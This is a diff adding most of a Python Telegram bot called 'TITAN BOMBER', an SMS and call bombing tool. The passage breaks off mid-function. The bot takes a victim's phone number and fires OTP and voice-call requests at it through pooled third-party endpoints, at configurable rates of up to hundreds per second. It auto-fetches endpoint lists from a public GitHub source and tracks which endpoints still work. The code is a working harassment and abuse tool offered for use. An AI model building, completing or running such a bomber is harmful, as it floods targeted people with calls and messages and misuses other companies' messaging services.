@@ -1,0 +1,1494 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+TITAN BOMBER v13 — Sawan (@UR_SAVAN)
+single file aiogram bot · SMS + CALL · live HUD · speed presets
+per-user limits (admin 48h / user 1h) · admin 4 slots · user 1 slot
+auto endpoint pool + health diag + auto fetch from public lists
+"""
+
+from __future__ import annotations
+
+import asyncio
+import html
+import json
+import os
+import random
+import re
+import sys
+import time
+from pathlib import Path
+
+try:
+    import aiohttp
+except Exception:  # pragma: no cover
+    aiohttp = None
+
+from aiogram import Bot, Dispatcher, F
+from aiogram.filters import Command, CommandStart
+from aiogram.types import CallbackQuery, InlineKeyboardButton, InlineKeyboardMarkup, Message
+
+# ─────────────────────────────  CONFIG  ─────────────────────────────
+
+BASE = Path(__file__).resolve().parent
+
+SERVICES_FILE = BASE / "services.json"
+REMOTE_FILE = BASE / "remote_services.json"
+ALIVE_FILE = BASE / "alive.json"
+TOKEN_FILE = BASE / "token.txt"
+ADMIN_FILE = BASE / "admin.txt"
+SOURCES_FILE = BASE / "sources.txt"
+
+CFG_FILE = BASE / "settings.json"
+
+# sab kuch admin panel se change hota hai → settings.json me save rehta hai
+DEFAULT_CFG = {
+    "limit_user": 3600,          # normal user ka time (sec)
+    "limit_admin": 48 * 3600,    # admin ka time (sec)
+    "slots_user": 1,             # normal user ek baar me kitne numbers
+    "slots_admin": 4,            # admin ek baar me kitne numbers
+    "default_speed": "NORMAL",
+    "speeds": [["SLOW", 5], ["NORMAL", 15], ["FAST", 40],
+               ["TURBO", 90], ["HIGH", 180], ["EXTREME", 350]],
+}
+CFG = json.loads(json.dumps(DEFAULT_CFG))
+SPEEDS = []
+RATE = {}
+
+
+def load_cfg():
+    global CFG, SPEEDS, RATE
+    cfg = json.loads(json.dumps(DEFAULT_CFG))
+    if CFG_FILE.exists():
+        try:
+            data = json.loads(CFG_FILE.read_text(encoding="utf-8", errors="ignore"))
+        except Exception as ex:
+            print("[cfg]", ex)
+            data = {}
+        if isinstance(data, dict):
+            for k in ("limit_user", "limit_admin", "slots_user", "slots_admin"):
+                v = data.get(k)
+                if isinstance(v, (int, float)) and int(v) > 0:
+                    cfg[k] = int(v)
+            sp = data.get("speeds")
+            if isinstance(sp, list):
+                out = []
+                for it in sp:
+                    try:
+                        n, r = str(it[0]).strip().upper(), int(it[1])
+                    except Exception:
+                        continue
+                    if n and r > 0:
+                        out.append([n, r])
+                if out:
+                    cfg["speeds"] = out
+            ds = str(data.get("default_speed") or "").strip().upper()
+            if any(n == ds for n, _ in cfg["speeds"]):
+                cfg["default_speed"] = ds
+    CFG = cfg
+    SPEEDS = [(n, int(r)) for n, r in cfg["speeds"]]
+    RATE = dict(SPEEDS)
+    if CFG["default_speed"] not in RATE:
+        CFG["default_speed"] = SPEEDS[0][0] if SPEEDS else "NORMAL"
+
+
+def save_cfg():
+    try:
+        CFG_FILE.write_text(json.dumps(CFG, indent=2), encoding="utf-8")
+    except Exception as ex:
+        print("[cfg save]", ex)
+
+
+REMOTE_TTL = 12 * 3600       # refresh public lists every 12h
+MAX_ENDPOINTS_PER_KIND = 2500
+
+UA = ("Mozilla/5.0 (Linux; Android 13; SM-G991B) AppleWebKit/537.36 "
+      "(KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36")
+
+# public endpoint lists (auto fetched, merged)
+DEFAULT_SOURCES = [
+    "https://raw.githubusercontent.com/TheSpeedX/TBomb/master/apidata.json",
+]
+
+# ───────────────────────  PREMIUM EMOJI (your ids)  ─────────────────
+# (normal emoji, custom_emoji_id)  →  id "0" = normal emoji use hoga
+# apna premium sticker id daal do:  "5368324170671202286"
+PE = {
+    "crown":  ("👑", "0"),
+    "fire":   ("🔥", "0"),
+    "rocket": ("🚀", "0"),
+    "bolt":   ("⚡", "0"),
+    "phone":  ("📞", "0"),
+    "sms":    ("💬", "0"),
+    "target": ("🎯", "0"),
+    "speed":  ("🎚", "0"),
+    "chart":  ("📊", "0"),
+    "shield": ("🛡", "0"),
+    "stop":   ("⏹", "0"),
+    "star":   ("⭐", "0"),
+    "lock":   ("🔒", "0"),
+    "ok":     ("✅", "0"),
+    "warn":   ("⚠️", "0"),
+    "clock":  ("⏱", "0"),
+    "admin":  ("⚙️", "0"),
+}
+
+
+def E(name: str) -> str:
+    em, eid = PE.get(name, ("", "0"))
+    if eid and eid != "0":
+        return f'<tg-emoji emoji-id="{eid}">{em}</tg-emoji>'
+    return em
+
+
+# ─────────────────────────────  TEXTS  ──────────────────────────────
+# {e:xxx} = premium emoji, {xxx} = variable
+
+T = {
+    "brand": "{e:crown} <b>Sᴀᴡᴀɴ · @UR_SAVAN</b>",
+
+    "start": (
+        "{e:crown} <b>Tɪᴛᴀɴ Bᴏᴍʙᴇʀ</b>\n"
+        "<i>Sᴀᴡᴀɴ · @UR_SAVAN</i>\n\n"
+        "{e:bolt} sms <b>{sms}</b> · {e:phone} call <b>{call}</b>\n"
+        "{e:ok} status: <b>{status}</b>\n\n"
+        "pick one 👇"
+    ),
+
+    "ask_number": (
+        "{e:sms} <b>ɴᴜᴍʙᴇʀ ʙʜᴇᴊᴏ</b>\n"
+        "<i>10 digit ya +91 — dono chalega</i>"
+    ),
+
+    "bad_number": "❌ ɢᴀʟᴀᴛ ɴᴜᴍʙᴇʀ — 10 digit bhejo",
+
+    "target": (
+        "{e:target} ᴛᴀʀɢᴇᴛ: <b>{phone}</b>\n"
+        "ᴍᴏᴅᴇ: {mode}\n"
+        "{e:speed} sᴘᴇᴇᴅ: <b>{speed}</b> · {rate}/s\n"
+        "{e:clock} ʟɪᴍɪᴛ: <b>{limit}</b>\n\n"
+        "▶️ sᴛᴀʀᴛ dabao"
+    ),
+
+    "speed_menu": "{e:speed} <b>sᴘᴇᴇᴅ</b>\n<i>pick one</i>",
+
+    "live": (
+        "{e:ok} <b>Bᴏᴍʙᴇʀ ᴏɴ</b> · {phone}\n"
+        "{mode} · {e:speed} {speed} · {rate}/s\n\n"
+        "{e:clock} {elapsed} / {limit} · ⏳ {left}\n"
+        "📨 sᴇɴᴛ <b>{sent}</b> · {e:target} ʜɪᴛ <b>{hit}</b>\n"
+        "✅ {ok} · ⛔ {bad} · {e:warn} {err}\n"
+        "{e:chart} ᴀʟɪᴠᴇ {alive}/{pool}"
+    ),
+
+    "stopped": (
+        "{e:stop} <b>sᴛᴏᴘᴘᴇᴅ</b>\n\n"
+        "📨 sᴇɴᴛ <b>{sent}</b> · {e:target} ʜɪᴛ <b>{hit}</b>\n"
+        "✅ {ok} · ⛔ {bad} · {e:warn} {err}\n"
+        "{e:clock} {elapsed}"
+    ),
+
+    "timeup": (
+        "{e:clock} <b>ᴛɪᴍᴇ ᴜᴘ</b>\n\n"
+        "📨 sᴇɴᴛ <b>{sent}</b> · {e:target} ʜɪᴛ <b>{hit}</b>\n"
+        "✅ {ok} · ⛔ {bad} · {e:warn} {err}\n"
+        "{e:clock} {elapsed}"
+    ),
+
+    "slot_full": (
+        "{e:lock} <b>{slots} sʟᴏᴛ ʙʜᴀʀ ɢᴀʏᴀ</b>\n"
+        "<i>pehle koi ek stop karo</i>"
+    ),
+
+    "global_off": "{e:lock} <b>sᴇʀᴠɪᴄᴇ ᴏꜰꜰ</b>\n<i>admin ne band kiya hai</i>",
+
+    "no_pool": "{e:warn} <b>ᴇɴᴅᴘᴏɪɴᴛs ɴᴀʜɪ ᴍɪʟᴇ</b>\n<i>/diag chala ke dekho</i>",
+
+    "stats": (
+        "{e:chart} <b>sᴛᴀᴛs</b>\n\n"
+        "sms <b>{sms}</b> · call <b>{call}</b>\n"
+        "ᴀʟɪᴠᴇ <b>{alive}</b> · ʀᴜɴɴɪɴɢ <b>{running}</b>\n"
+        "sᴇʀᴠɪᴄᴇ: <b>{status}</b>"
+    ),
+
+    "guide": (
+        "{e:star} <b>ɢᴜɪᴅᴇ</b>\n\n"
+        "1. ⚡ sms ya 📞 call choose karo\n"
+        "2. ɴᴜᴍʙᴇʀ bhejo (10 digit)\n"
+        "3. sᴘᴇᴇᴅ pick karke ▶️ sᴛᴀʀᴛ dabao\n"
+        "4. ʟɪᴠᴇ panel har 2 sec update hota hai\n\n"
+        "⏹ sᴛᴏᴘ se band · ⏱ limit apne aap khatam\n"
+        "🧪 /diag 9876543210 — endpoints check\n"
+        "👤 /plan — apni limit dekho"
+    ),
+
+    "plan": (
+        "{e:star} <b>ᴍʏ ᴘʟᴀɴ</b>\n\n"
+        "ʀᴏʟᴇ: <b>{role}</b>\n"
+        "⏱ ʟɪᴍɪᴛ: <b>{limit}</b>\n"
+        "🎯 sʟᴏᴛs: <b>{slots}</b>\n"
+        "🟢 ʀᴜɴɴɪɴɢ: <b>{running}</b>"
+    ),
+
+    "diag_prompt": (
+        "{e:shield} <b>ᴛᴇsᴛ ᴀᴘɪ</b>\n"
+        "<i>bhejo:</i> <code>/diag 9876543210</code>"
+    ),
+
+    "diag_running": "{e:shield} <b>ᴄʜᴇᴄᴋɪɴɢ…</b> <i>{n} endpoints</i>",
+
+    "diag_done": (
+        "{e:ok} <b>ᴅɪᴀɢ ᴅᴏɴᴇ</b>\n\n"
+        "sms: <b>{sms_alive}</b>/{sms_all} ᴀʟɪᴠᴇ\n"
+        "call: <b>{call_alive}</b>/{call_all} ᴀʟɪᴠᴇ\n"
+        "{e:clock} {sec}s"
+    ),
+
+    "admin_panel": (
+        "{e:admin} <b>ᴀᴅᴍɪɴ ᴘᴀɴᴇʟ</b>\n\n"
+        "sᴇʀᴠɪᴄᴇ: <b>{status}</b>\n"
+        "sᴍs: {sms} · call: {call}\n"
+        "ᴀʟɪᴠᴇ: {alive} · ʀᴜɴɴɪɴɢ: {running}\n\n"
+        "👤 ᴜsᴇʀ: <b>{ulimit}</b> · <b>{uslots}</b> sʟᴏᴛs\n"
+        "👑 ᴀᴅᴍɪɴ: <b>{alimit}</b> · <b>{aslots}</b> sʟᴏᴛs\n"
+        "🎚 ᴅᴇꜰᴀᴜʟᴛ sᴘᴇᴇᴅ: <b>{dspeed}</b>\n\n"
+        "<i>neeche koi bhi option dabao → change kar do</i>"
+    ),
+
+    "adm_edit_prompt": (
+        "{e:admin} <b>{label}</b>\n\n"
+        "ᴀʙʜɪ: <b>{cur}</b>\n\n"
+        "<i>{howto}</i>\n\n"
+        "<i>cancel: /cancel ya ✖ button</i>"
+    ),
+
+    "adm_saved": "{e:ok} <b>{label}</b> → <b>{val}</b>",
+    "adm_bad_input": "❌ ɢᴀʟᴀᴛ ᴠᴀʟᴜᴇ\n<i>{howto}</i>",
+    "adm_speed_menu": "{e:speed} <b>sᴘᴇᴇᴅ ʀᴀᴛᴇs</b>\n<i>pick one → rate change karo</i>",
+    "adm_dspeed_menu": "{e:speed} <b>ᴅᴇꜰᴀᴜʟᴛ sᴘᴇᴇᴅ</b>\n<i>pick one</i>",
+    "adm_cancelled": "<i>cancel</i>",
+
+    "id_msg": "🪪 ʏᴏᴜʀ ɪᴅ: <code>{uid}</code>",
+    "help_msg": (
+        "{e:star} <b>ᴄᴏᴍᴍᴀɴᴅs</b>\n\n"
+        "/start — menu\n/stop — apna bomber band\n"
+        "/plan — limit & slots\n/diag 9876543210 — api check\n"
+        "/id — tera id"
+    ),
+    "stopped_ok": "{e:stop} <b>sᴛᴏᴘᴘᴇᴅ</b>",
+    "nothing_running": "<i>kuch chal nahi raha</i>",
+    "reloaded": "{e:ok} ʀᴇʟᴏᴀᴅᴇᴅ · sms {sms} · call {call}",
+    "unknown": "<i>menu se choose karo</i>",
+    "back": "🔙 Bᴀᴄᴋ",
+    "btn_sms": "⚡ Sᴍs",
+    "btn_call": "📞 Cᴀʟʟ",
+    "btn_stats": "📊 Sᴛᴀᴛs",
+    "btn_guide": "📖 Gᴜɪᴅᴇ",
+    "btn_plan": "👤 Mʏ ᴘʟᴀɴ",
+    "btn_diag": "🧪 Tᴇsᴛ API",
+    "btn_admin": "⚙️ Aᴅᴍɪɴ",
+    "btn_start": "▶️ Sᴛᴀʀᴛ",
+    "btn_speed": "🎚 Sᴘᴇᴇᴅ",
+    "btn_stop": "⏹ Sᴛᴏᴘ",
+    "btn_on": "🟢 ON",
+    "btn_off": "🔴 OFF",
+    "btn_reload": "🔄 Rᴇʟᴏᴀᴅ",
+    "btn_ulimit": "⏱ Uꜱᴇʀ ᴛɪᴍᴇ",
+    "btn_uslots": "🎯 Uꜱᴇʀ ꜱʟᴏᴛꜱ",
+    "btn_alimit": "⏱ Aᴅᴍɪɴ ᴛɪᴍᴇ",
+    "btn_aslots": "🎯 Aᴅᴍɪɴ ꜱʟᴏᴛꜱ",
+    "btn_speeds": "🎚 Sᴘᴇᴇᴅꜱ",
+    "btn_dspeed": "⚡ Dᴇꜰᴀᴜʟᴛ ꜱᴘᴇᴇᴅ",
+    "btn_cancel": "✖ Cᴀɴᴄᴇʟ",
+    "btn_adm_back": "🔙 Aᴅᴍɪɴ",
+}
+
+load_cfg()
+
+PLACEHOLDER_RE = re.compile(r"\{[a-z_0-9]+\}")
+
+
+def R(text: str, **kw) -> str:
+    """render text: {e:name} → premium emoji, {key} → value"""
+    text = re.sub(r"\{e:(\w+)\}", lambda m: E(m.group(1)), text)
+    for k, v in kw.items():
+        text = text.replace("{" + k + "}", str(v))
+    return text
+
+
+def fmt_sec(sec: int) -> str:
+    sec = max(0, int(sec))
+    h, m, s = sec // 3600, (sec % 3600) // 60, sec % 60
+    if h:
+        return f"{h}h {m:02d}m"
+    if m:
+        return f"{m}m {s:02d}s"
+    return f"{s}s"
+
+
+def parse_duration(text: str):
+    """30m / 1h / 1h30m / 3600s / 30(=30 min) → seconds, galat ho to None"""
+    s = re.sub(r"\s+", "", str(text or "").lower())
+    if not s:
+        return None
+    if s.isdigit():
+        return int(s) * 60
+    if re.sub(r"\d+[smhd]", "", s):
+        return None
+    total = 0
+    for n, u in re.findall(r"(\d+)([smhd])", s):
+        n = int(n)
+        total += n if u == "s" else n * 60 if u == "m" else n * 3600 if u == "h" else n * 86400
+    return total if total > 0 else None
+
+
+ADM_FIELDS = {
+    "limit_user": ("⏱ Uꜱᴇʀ ᴛɪᴍᴇ",
+                   "30m · 1h · 2h · 1h30m · 90s\nplain number = minutes (30 → 30 min)"),
+    "limit_admin": ("⏱ Aᴅᴍɪɴ ᴛɪᴍᴇ",
+                    "30m · 1h · 2h · 1h30m · 90s\nplain number = minutes (30 → 30 min)"),
+    "slots_user": ("🎯 Uꜱᴇʀ ꜱʟᴏᴛꜱ",
+                   "1 - 50\nek user ek baar me kitne numbers chala sakta hai"),
+    "slots_admin": ("🎯 Aᴅᴍɪɴ ꜱʟᴏᴛꜱ",
+                    "1 - 50\nadmin ek baar me kitne numbers chala sakta hai"),
+}
+
+
+def adm_field_info(key: str):
+    """(label, current value, howto) — key: limit_user / slots_user / speed:NAME"""
+    if key in ADM_FIELDS:
+        label, howto = ADM_FIELDS[key]
+        if key.startswith("limit_"):
+            cur = fmt_sec(CFG[key])
+        else:
+            cur = str(CFG[key])
+        return label, cur, howto
+    if key.startswith("speed:"):
+        name = key.split(":", 1)[1]
+        rate = RATE.get(name, 0)
+        return f"🎚 {name} ʀᴀᴛᴇ", f"{rate}/s", "1 - 5000\nper second requests"
+    return "", "", ""
+
+
+# ─────────────────────────────  CONFIG IO  ──────────────────────────
+
+def read_token() -> str:
+    if TOKEN_FILE.exists():
+        t = TOKEN_FILE.read_text(encoding="utf-8", errors="ignore").strip()
+        if t:
+            return t.split()[0]
+    for name in ("BOT_TOKEN", "TOKEN"):
+        t = os.environ.get(name)
+        if t:
+            return t.strip()
+    return ""
+
+
+DEFAULT_ADMINS = {5338271513}   # admin id baked in (admin.txt optional)
+
+
+def read_admins() -> set:
+    ids = set(DEFAULT_ADMINS)
+    if ADMIN_FILE.exists():
+        for part in re.split(r"[,\s]+", ADMIN_FILE.read_text(encoding="utf-8", errors="ignore")):
+            if part.strip().isdigit():
+                ids.add(int(part))
+    cfg = BASE / "config.json"
+    if cfg.exists():
+        try:
+            data = json.loads(cfg.read_text(encoding="utf-8", errors="ignore"))
+            for k in ("admin_id", "admin", "admins"):
+                v = data.get(k)
+                if isinstance(v, int):
+                    ids.add(v)
+                elif isinstance(v, list):
+                    for x in v:
+                        if str(x).isdigit():
+                            ids.add(int(x))
+        except Exception:
+            pass
+    env = os.environ.get("ADMIN_ID")
+    if env and env.isdigit():
+        ids.add(int(env))
+    return ids
+
+
+ADMINS = read_admins()
+
+# ───────────────────────  ENDPOINT NORMALIZATION  ───────────────────
+
+CALL_WORDS = ("call", "voice", "ring", "missed", "ivr")
+ALIVE: set = set()
+
+
+def phone_ctx(raw: str) -> dict:
+    d = re.sub(r"\D", "", raw or "")
+    if len(d) == 12 and d.startswith("91"):
+        local, cc = d[2:], "91"
+    elif len(d) == 11 and d.startswith("0"):
+        local, cc = d[1:], "91"
+    elif len(d) > 10:
+        local, cc = d[-10:], (d[:-10] or "91")
+    else:
+        local, cc = d, "91"
+    return {
+        "{target}": local,
+        "{local}": local,
+        "{num}": local,
+        "{number}": local,
+        "{phone}": local,
+        "{mobile}": local,
+        "{msisdn}": local,
+        "{intl}": cc + local,
+        "{full}": cc + local,
+        "{cc}": cc,
+        "{ua}": UA,
+    }
+
+
+def rstr(s, ph):
+    if not isinstance(s, str):
+        return s
+    for k, v in ph.items():
+        if k in s:
+            s = s.replace(k, v)
+    return s
+
+
+def robj(o, ph):
+    if isinstance(o, dict):
+        return {rstr(k, ph): robj(v, ph) for k, v in o.items()}
+    if isinstance(o, list):
+        return [robj(x, ph) for x in o]
+    if isinstance(o, str):
+        return rstr(o, ph)
+    return o
+
+
+def _kind_of(e, section):
+    raw = str(e.get("kind") or e.get("class") or e.get("category") or e.get("type") or "").lower()
+    if raw in ("call", "voice"):
+        return "call"
+    if raw in ("sms", "message", "text"):
+        return "sms"
+    tags = [str(t).lower() for t in (e.get("tags") or []) if str(t).strip()]
+    if any(t in ("call", "voice", "ivr") for t in tags):
+        return "call"
+    if section in ("sms", "call"):
+        return section
+    blob = (str(e.get("url", "")) + " " + str(e.get("name", ""))).lower()
+    return "call" if any(w in blob for w in CALL_WORDS) else "sms"
+
+
+def _maybe_json(v):
+    """string me JSON ho to dict bana do"""
+    if isinstance(v, str):
+        s = v.strip()
+        if (s.startswith("{") and s.endswith("}")) or (s.startswith("[") and s.endswith("]")):
+            try:
+                return json.loads(s)
+            except Exception:
+                pass
+    return v
+
+
+def _norm(raw, section=None):
+    if not isinstance(raw, dict):
+        return None
+    url = raw.get("url") or raw.get("endpoint") or raw.get("api") or raw.get("link")
+    if not isinstance(url, str) or not url.startswith("http"):
+        return None
+    typ = str(raw.get("type") or "").upper()
+    method = str(raw.get("method") or (typ if typ in ("GET", "POST", "PUT", "PATCH") else "POST")).upper()
+    if method not in ("GET", "POST", "PUT", "PATCH"):
+        method = "POST"
+
+    headers = raw.get("headers") or raw.get("header") or {}
+    headers = _maybe_json(headers)
+    if not isinstance(headers, dict):
+        headers = {}
+    headers = {str(k): str(v) for k, v in headers.items()}
+
+    data = None
+    is_json = False
+    for key in ("data", "payload", "body", "params", "form", "json_body"):
+        if key in raw and raw[key] not in (None, "", {}, []):
+            data = raw[key]
+            break
+    if data is None and raw.get("json") not in (None, "", {}, []):
+        data = raw["json"]
+        is_json = True
+    if data is None and isinstance(raw.get("params"), (dict, list)):
+        data = raw["params"]
+    data = _maybe_json(data)
+    if isinstance(data, str):
+        # raw string body → json flag ho to json samjho
+        pass
+
+    ct = ""
+    for k, v in headers.items():
+        if k.lower() == "content-type":
+            ct = v.lower()
+    if "json" in ct:
+        is_json = True
+
+    ind = (raw.get("identifier") or raw.get("success") or raw.get("expect")
+           or raw.get("token") or raw.get("indicator") or raw.get("match"))
+    if isinstance(ind, str):
+        ind = [ind]
+    elif isinstance(ind, list):
+        ind = [str(x) for x in ind if x]
+    else:
+        ind = []
+    ind = [x for x in ind if x and x.strip().lower() not in ("2xx", "200", "true")]
+
+    kind = _kind_of(raw, section)
+    key = url + "|" + method + "|" + json.dumps(data, sort_keys=True, default=str)[:300]
+
+    return {
+        "url": url,
+        "method": method,
+        "data": data,
+        "headers": headers,
+        "json": is_json,
+        "kind": kind,
+        "ind": ind,
+        "name": str(raw.get("name") or ""),
+        "key": key,
+    }
+
+
+def flatten(raw, section=None):
+    out = []
+    if isinstance(raw, list):
+        for e in raw:
+            n = _norm(e, section)
+            if n:
+                out.append(n)
+    elif isinstance(raw, dict):
+        if isinstance(raw.get("url"), str):
+            n = _norm(raw, section)
+            if n:
+                out.append(n)
+        else:
+            for k, v in raw.items():
+                sec = k.lower() if str(k).lower() in ("sms", "call") else section
+                out.extend(flatten(v, sec))
+    return out
+
+
+def read_json(path):
+    try:
+        return json.loads(path.read_text(encoding="utf-8", errors="ignore"))
+    except Exception as ex:
+        print(f"[warn] {path.name}: {ex}")
+        return None
+
+
+SERVICES = {"sms": [], "call": []}
+_SEEN = {"sms": set(), "call": set()}
+
+
+def add_service(ep):
+    if not ep:
+        return False
+    k = ep["kind"]
+    if ep["key"] in _SEEN[k]:
+        return False
+    if len(SERVICES[k]) >= MAX_ENDPOINTS_PER_KIND:
+        return False
+    _SEEN[k].add(ep["key"])
+    SERVICES[k].append(ep)
+    return True
+
+
+def load_services(reload=False):
+    global SERVICES, _SEEN
+    SERVICES = {"sms": [], "call": []}
+    _SEEN = {"sms": set(), "call": set()}
+
+    for path in (SERVICES_FILE, REMOTE_FILE):
+        if path.exists():
+            raw = read_json(path)
+            if raw is not None:
+                for ep in flatten(raw):
+                    add_service(ep)
+
+    # alive first
+    for k in ("sms", "call"):
+        SERVICES[k].sort(key=lambda e: (0 if e["key"] in ALIVE else 1))
+
+    print(f"[load] services: sms={len(SERVICES['sms'])} call={len(SERVICES['call'])}")
+    return SERVICES
+
+
+def load_alive():
+    if ALIVE_FILE.exists():
+        raw = read_json(ALIVE_FILE) or {}
+        keys = raw.get("keys") if isinstance(raw, dict) else raw
+        if isinstance(keys, list):
+            ALIVE.update(str(k) for k in keys)
+
+
+def save_alive():
+    try:
+        ALIVE_FILE.write_text(json.dumps({"keys": sorted(ALIVE), "ts": int(time.time())}),
+                              encoding="utf-8")
+    except Exception as ex:
+        print("[alive save]", ex)
+
+
+def load_sources():
+    src = list(DEFAULT_SOURCES)
+    if SOURCES_FILE.exists():
+        for line in SOURCES_FILE.read_text(encoding="utf-8", errors="ignore").splitlines():
+            line = line.strip()
+            if line.startswith("http"):
+                src.append(line)
+    return src
+
+
+async def fetch_remote(session=None):
+    """pull public endpoint lists → remote_services.json"""
+    urls = load_sources()
+    own = session is None
+    if own:
+        session = aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=8))
+    got = []
+    try:
+        for url in urls:
+            try:
+                async with session.get(url, timeout=aiohttp.ClientTimeout(total=15)) as r:
+                    if r.status != 200:
+                        continue
+                    raw = await r.json(content_type=None)
+                for ep in flatten(raw):
+                    got.append(ep)
+            except Exception as ex:
+                print(f"[remote] {url.split('/')[-1]}: {ex}")
+    finally:
+        if own:
+            await session.close()
+    if got:
+        # dedupe & write raw-ish normalized form
+        seen = set()
+        out = []
+        for ep in got:
+            if ep["key"] in seen:
+                continue
+            seen.add(ep["key"])
+            out.append({
+                "url": ep["url"], "method": ep["method"], "data": ep["data"],
+                "headers": ep["headers"], "json": ep["json"],
+                "kind": ep["kind"], "ind": ep["ind"], "name": ep["name"],
+            })
+        try:
+            REMOTE_FILE.write_text(json.dumps(out)[:], encoding="utf-8")
+        except Exception as ex:
+            print("[remote save]", ex)
+        print(f"[remote] fetched {len(out)} endpoints")
+    return len(got)
+
+
+# ──────────────────────────────  ENGINE  ────────────────────────────
+
+BAD_BODY = ('"success":false', '"success": false', '"status":false', '"status": false',
+            '"error":true', '"error": true')
+
+
+def judge(status: int, body: str, inds):
+    low = (body or "").lower()
+    if status in (0, 403, 404, 405, 429):
+        return False, False
+    hard_fail = any(b in low for b in BAD_BODY)
+    hit = False
+    for i in inds:
+        if i and i.lower() in low:
+            hit = True
+            break
+    if not hit and 200 <= status < 300 and not hard_fail:
+        hit = True
+    if hard_fail:
+        hit = False
+    alive = status in (200, 201, 202, 400, 422)
+    return hit, alive
+
+
+async def fire(session, ep, ph):
+    url = rstr(ep["url"], ph)
+    headers = {rstr(k, ph): rstr(v, ph) for k, v in (ep.get("headers") or {}).items()}
+    headers.setdefault("User-Agent", ph["{ua}"])
+    data = robj(ep["data"], ph) if ep.get("data") is not None else None
+    timeout = aiohttp.ClientTimeout(total=8)
+    method = ep["method"]
+    if method == "GET":
+        params = data if isinstance(data, dict) else None
+        async with session.get(url, params=params, headers=headers,
+                               timeout=timeout, ssl=False) as r:
+            text = (await r.text(errors="ignore"))[:4000]
+            return r.status, text
+    kw = {}
+    if ep["json"] and isinstance(data, (dict, list)):
+        kw["json"] = data
+    elif isinstance(data, dict):
+        kw["data"] = {k: (json.dumps(v) if isinstance(v, (dict, list)) else v)
+                      for k, v in data.items()}
+    elif isinstance(data, str):
+        kw["data"] = data
+    async with session.request(method, url, headers=headers, timeout=timeout, **kw) as r:
+        text = (await r.text(errors="ignore"))[:4000]
+        return r.status, text
+
+
+class Job:
+    __slots__ = ("jid", "uid", "chat_id", "phone", "mode", "speed", "limit",
+                 "started", "ends", "stop", "sent", "hit", "ok", "bad", "err",
+                 "alive", "pool", "msg_id", "ph", "alive_keys")
+
+    def __init__(self, jid, uid, chat_id, phone, mode, speed, limit):
+        self.jid = jid
+        self.uid = uid
+        self.chat_id = chat_id
+        self.phone = phone
+        self.mode = mode
+        self.speed = speed
+        self.limit = limit
+        self.started = time.time()
+        self.ends = self.started + limit
+        self.stop = False
+        self.sent = self.hit = self.ok = self.bad = self.err = 0
+        self.alive = 0
+        self.pool = 0
+        self.msg_id = None
+        self.ph = phone_ctx(phone)
+        self.alive_keys = set()
+
+
+JOBS = {}
+USER_JOBS = {}
+JID = [0]
+GLOBAL_ON = True
+
+
+def new_jid() -> int:
+    JID[0] += 1
+    return JID[0]
+
+
+async def engine(job: Job, pool, session):
+    rate = RATE.get(job.speed, 15)
+    sem = asyncio.Semaphore(max(8, min(400, int(rate))))
+    cooldown = max(1.0, len(pool) / max(rate, 1))
+    cd = {}
+    cursor = [0]
+    tick = 0.05
+    per_tick = max(1, int(round(rate * tick)))
+    tasks = set()
+
+    def pick(now):
+        n = len(pool)
+        for _ in range(n):
+            idx = cursor[0] % n
+            cursor[0] += 1
+            if cd.get(idx, 0) <= now:
+                return idx, pool[idx]
+        return None, None
+
+    async def one(ep):
+        async with sem:
+            try:
+                st, body = await fire(session, ep, job.ph)
+            except Exception:
+                job.sent += 1
+                job.err += 1
+                return
+            job.sent += 1
+            hit, alive = judge(st, body, ep["ind"])
+            if st < 400:
+                job.ok += 1
+            elif st < 500:
+                job.bad += 1
+            else:
+                job.err += 1
+            if hit:
+                job.hit += 1
+            if alive and ep["key"] not in job.alive_keys:
+                job.alive_keys.add(ep["key"])
+                ALIVE.add(ep["key"])
+                job.alive = len(job.alive_keys)
+
+    next_tick = time.monotonic()
+    while not job.stop and time.time() < job.ends and GLOBAL_ON:
+        now = time.monotonic()
+        if now >= next_tick:
+            next_tick = now + tick
+            for _ in range(per_tick):
+                if job.stop or time.time() >= job.ends or not GLOBAL_ON:
+                    break
+                idx, ep = pick(now)
+                if ep is None:
+                    break
+                cd[idx] = now + cooldown
+                t = asyncio.create_task(one(ep))
+                tasks.add(t)
+                t.add_done_callback(tasks.discard)
+        await asyncio.sleep(0.005)
+
+    if tasks:
+        await asyncio.gather(*list(tasks), return_exceptions=True)
+
+
+def panel_text(job: Job) -> str:
+    now = time.time()
+    return R(
+        T["live"],
+        phone=job.phone,
+        mode="💬 sᴍs" if job.mode == "sms" else "📞 call",
+        speed=job.speed,
+        rate=RATE.get(job.speed, 15),
+        elapsed=fmt_sec(now - job.started),
+        limit=fmt_sec(job.limit),
+        left=fmt_sec(job.ends - now),
+        sent=job.sent,
+        hit=job.hit,
+        ok=job.ok,
+        bad=job.bad,
+        err=job.err,
+        alive=job.alive,
+        pool=job.pool,
+    )
+
+
+def kb_job(job: Job):
+    return InlineKeyboardMarkup(inline_keyboard=[[
+        InlineKeyboardButton(text=T["btn_stop"], callback_data=f"stop:{job.jid}")
+    ]])
+
+
+async def edit_msg(chat_id, msg_id, text, kb=None):
+    if not msg_id or not BOT:
+        return
+    try:
+        await BOT.edit_message_text(text=text, chat_id=chat_id, message_id=msg_id,
+                                    reply_markup=kb, parse_mode="HTML",
+                                    disable_web_page_preview=True)
+    except Exception as ex:
+        if "message is not modified" not in str(ex):
+            print("[edit]", ex)
+
+
+async def send_msg(chat_id, text, kb=None):
+    if not BOT:
+        return None
+    try:
+        return await BOT.send_message(chat_id, text, reply_markup=kb,
+                                      parse_mode="HTML", disable_web_page_preview=True)
+    except Exception as ex:
+        print("[send]", ex)
+        return None
+
+
+async def run_job(bot, job: Job):
+    pool = [e for e in SERVICES[job.mode]]
+    if not pool:
+        await send_msg(job.chat_id, R(T["no_pool"]))
+        finish_job(job)
+        return
+    job.pool = len(pool)
+
+    m = await send_msg(job.chat_id, panel_text(job), kb_job(job))
+    job.msg_id = m.message_id if m else None
+
+    session = aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=80, ttl_dns_cache=300))
+    eng = asyncio.create_task(engine(job, pool, session))
+    try:
+        while not eng.done():
+            await asyncio.sleep(2)
+            await edit_msg(job.chat_id, job.msg_id, panel_text(job), kb_job(job))
+            if time.time() >= job.ends:
+                job.stop = True
+        await asyncio.gather(eng, return_exceptions=True)
+    except Exception as ex:
+        print("[job]", ex)
+        job.stop = True
+    finally:
+        try:
+            await session.close()
+        except Exception:
+            pass
+
+    now = time.time()
+    if job.stop and now < job.ends:
